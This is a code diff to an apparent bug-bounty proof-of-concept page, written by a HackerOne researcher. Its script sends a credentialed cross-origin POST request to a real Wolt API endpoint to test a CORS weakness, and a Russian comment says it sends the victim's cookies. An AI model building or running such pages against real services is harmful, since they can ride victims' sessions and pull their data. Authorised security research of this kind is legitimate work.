@@ -11,15 +11,20 @@
     <script>
         document.getElementById('startBtn').addEventListener('click', function() {
             const output = document.getElementById('output');
-            output.textContent = 'Отправка запроса...';
+            output.textContent = 'Отправка POST-запроса...';
 
             fetch('https://gatekeeper.wolt.com/v1/consumer', {
-                method: 'GET', 
+                method: 'POST', // ИЗМЕНИЛИ НА POST
                 headers: {
                     'Content-Type': 'application/json',
-                    'X-HackerOne-Research': 'mr_chigur' // Ваш ник на H1
+                    'X-HackerOne-Research': 'mr_chigur'
                 },
-                credentials: 'include' // Отправляем куки жертвы
+                // Отправляем пустой JSON или фейковое событие телеметрии
+                body: JSON.stringify({
+                    "event": "cors_test",
+                    "timestamp": Date.now()
+                }),
+                credentials: 'include' 
             })
             .then(response => {
                 if (!response.ok) {
